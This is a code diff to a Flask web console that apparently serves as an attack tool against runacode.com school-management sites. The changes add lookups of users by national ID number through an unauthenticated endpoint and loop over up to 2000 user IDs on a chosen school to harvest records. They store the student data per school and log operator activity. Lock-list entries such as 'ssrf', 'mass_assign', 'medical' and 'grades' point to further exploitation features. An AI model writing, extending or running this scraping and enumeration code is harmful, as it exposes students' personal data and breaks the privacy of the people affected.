@@ -28,7 +28,7 @@ else:
 import requests
 import urllib3
 from bs4 import BeautifulSoup
-from flask import Flask, jsonify, request, send_from_directory, make_response
+from flask import Flask, jsonify, request, send_from_directory, make_response, redirect
 
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
@@ -170,7 +170,7 @@ LOCKABLE = [
     "debug", "headers", "whoops", "cambiadatos", "voting", "borrar", "name",
     "mass_assign", "ssrf", "cors", "redirect", "racer",
     "anon_cedula", "msg_detail", "tasks_bola", "grades_bola", "medical", "teacher_sup",
-    "users",
+    "users", "ue_students", "ues", "users_activity",
 ]
 
 ADMIN_SETTINGS = {
@@ -241,6 +241,9 @@ def protect_api_routes():
     if request.path in ("/api/login", "/api/login/diagnose", "/api/access/request",
                         "/api/status", "/api/panel/resolve", "/api/panel/target"):
         return None
+    try: jarx_db.track_activity(_current_username(), request.method + " " + request.path,
+                                _current_target())
+    except Exception: pass
     if is_admin() or is_authorized():
         return check_origin()
     return jsonify(ok=False, denied=True, error="Acceso denegado"), 401
@@ -776,7 +779,7 @@ def _prune_old_jobs():
 # ---------------------------------------------------------------- static + admin
 @app.route("/")
 def index():
-    return send_from_directory(HERE, "console.html")
+    return redirect("/panel")
 
 
 @app.route("/panel")
@@ -795,6 +798,8 @@ def api_panel_resolve():
         if not m:
             return jsonify(ok=False, error="Formato inválido: https://xxxx.runacode.com"), 400
         base = f"https://{m.group(1)}.runacode.com"
+        try: jarx_db.register_ue(base)
+        except Exception: pass
         probe = proxy("GET", f"{base}/public/login", sess=_anon_session())
         return jsonify(ok=True, mode="url", base=base, public=base + "/public",
                        mobile=base + "/runapimovil/public",
@@ -803,32 +808,27 @@ def api_panel_resolve():
     ced = re.sub(r"\D", "", str(b.get("cedula") or ""))
     if not ced:
         return jsonify(ok=False, error="Cédula requerida"), 400
-    entry = "https://runachay.runacode.com/public/"
-    s = _anon_session()
     try:
-        r0 = s.get(entry, timeout=15, verify=False, allow_redirects=False)
-        csrf = scrape_csrf(r0.text)
-        form = {"_token": csrf or "", "cedula": ced}
-        for ep in (entry, entry + "login", entry + "buscarunidadeducativa"):
-            try:
-                r = s.post(ep, data=form, headers={"Referer": entry},
-                           timeout=15, verify=False, allow_redirects=False)
-                loc = r.headers.get("Location", "")
-                m = re.search(r"https?://([A-Za-z0-9-]+)\.runacode\.com",
-                              loc + " " + (r.text or "")[:4000])
-                if m and m.group(1) not in ("runachay", "nuevoshorizontes"):
-                    base = f"https://{m.group(1)}.runacode.com"
-                    return jsonify(ok=True, mode="cedula", base=base,
-                                   public=base + "/public", mobile=base + "/runapimovil/public",
-                                   location=loc, source=ep)
-                if loc and "runacode.com" in loc:
-                    return jsonify(ok=True, mode="cedula", location=loc,
-                                   base="", note="Redirección recibida; revisa la URL")
-            except Exception:
-                continue
+        r = proxy("GET",
+                  "https://runachay.runacode.com/public/usuariocliente/" + urllib.parse.quote(ced),
+                  sess=_anon_session(),
+                  headers={"Accept": "application/json", "X-Requested-With": "XMLHttpRequest"})
+        data = _json_or_text(r.get("text", ""))
+        if isinstance(data, list) and data and isinstance(data[0], dict):
+            rec = data[0]
+            ruta = str(rec.get("ruta") or "").replace("/runapimovil", "")
+            m = re.search(r"https://([A-Za-z0-9-]+)\.runacode\.com", ruta)
+            if m:
+                base = f"https://{m.group(1)}.runacode.com"
+                try: jarx_db.register_ue(base, rec.get("nombresusu") or "")
+                except Exception: pass
+                return jsonify(ok=True, mode="cedula", base=base,
+                               public=base + "/public", mobile=base + "/runapimovil/public",
+                               ue=rec.get("nombresusu"), login=rec.get("login"),
+                               login_url=base + "/login/" + ced)
+        return jsonify(ok=False, error="Cédula no encontrada o sin UE activa"), 404
     except Exception as e:
         return jsonify(ok=False, error=redact(str(e))), 502
-    return jsonify(ok=False, error="No se pudo resolver la UE con esa cédula"), 404
 
 
 @app.route("/healthz", methods=["GET"])
@@ -865,6 +865,7 @@ def api_panel_target():
             return jsonify(ok=False, error="URL inválida"), 400
         try:
             jarx_db.set_setting("target_ue", base)
+            jarx_db.register_ue(base)
         except Exception:
             pass
     base = ""
@@ -875,6 +876,34 @@ def api_panel_target():
     return jsonify(ok=True, base=base or TARGET,
                    public=(base or TARGET) + "/public",
                    mobile=(base or TARGET) + "/runapimovil/public")
+
+
+@app.route("/api/admin/ues", methods=["GET"])
+def api_admin_ues():
+    if not is_admin(): return jsonify(ok=False, error="Solo admin"), 403
+    try: return jsonify(ok=True, ues=jarx_db.list_ues())
+    except Exception as e: return jsonify(ok=False, error=redact(str(e))), 500
+
+
+@app.route("/api/admin/users-activity", methods=["GET"])
+def api_admin_users_activity():
+    if not is_admin(): return jsonify(ok=False, error="Solo admin"), 403
+    try:
+        return jsonify(ok=True, activity=jarx_db.list_activity(),
+                       allowed=jarx_db.list_allowed())
+    except Exception as e: return jsonify(ok=False, error=redact(str(e))), 500
+
+
+@app.route("/api/ue/students", methods=["GET"])
+def api_ue_students():
+    err = check_locked("ue_students")
+    if err: return err
+    base = request.args.get("ue") or _current_target()
+    q = request.args.get("q", "")
+    try:
+        return jsonify(ok=True, ue=base, total=jarx_db.ue_students_count(base),
+                       students=jarx_db.list_ue_students(base, q))
+    except Exception as e: return jsonify(ok=False, error=redact(str(e))), 500
 
 
 @app.route("/api/status", methods=["GET"])
@@ -890,6 +919,13 @@ def api_status():
         allow_rangs_raids=jarx_db.allow_rangs_raids() if _db_ok() else True,
         raid_flags=jarx_db.raid_flags() if _db_ok() else {},
     )
+
+
+def _current_target() -> str:
+    try:
+        return jarx_db.get_setting("target_ue", "") or TARGET
+    except Exception:
+        return TARGET
 
 
 def _db_ok() -> bool:
@@ -922,6 +958,8 @@ def api_login():
                            cookies=list(get_session(sid).cookies.get_dict().keys()))
             set_signed_cookie(resp, "rc_admin", "1")
             set_signed_cookie(resp, "rc_sid", sid)
+            try: jarx_db.track_activity(user, "login", _current_target())
+            except Exception: pass
             audit("login", f"admin:{user}", "warn")
             return resp
         audit("login_failed", f"admin:{user}", "warn")
@@ -940,6 +978,8 @@ def api_login():
     resp = jsonify(ok=True, admin=False, working_field="username",
                    cookies=list(get_session(sid).cookies.get_dict().keys()))
     set_signed_cookie(resp, "rc_sid", sid)
+    try: jarx_db.track_activity(user, "login", _current_target())
+    except Exception: pass
     audit("login", f"user:{user}", "info")
     return resp
 
@@ -1935,14 +1975,16 @@ def api_users_scan():
     if start < 1 or end < start or end - start > 2000:
         return jsonify(ok=False, error="Rango inválido (máx 2000 IDs)"), 400
     sess = get_session(sid_from_request())
+    base = _current_target()
     saved, failed, samples = 0, 0, []
     for uid in range(start, end + 1):
-        r = proxy("GET", f"{TARGET}/public/buscarusuario/{uid}", sess=sess,
+        r = proxy("GET", f"{base}/public/buscarusuario/{uid}", sess=sess,
                   headers={"User-Agent": UA, "Accept": "application/json"})
         rec = _json_or_text(r.get("text", "")) if r.get("ok") else None
         if isinstance(rec, dict) and rec.get("id") is not None:
             try:
                 jarx_db.save_user(int(rec["id"]), rec)
+                jarx_db.save_ue_student(base, int(rec["id"]), rec)
                 saved += 1
                 if len(samples) < 5:
                     samples.append({"id": rec["id"], "login": rec.get("login"),
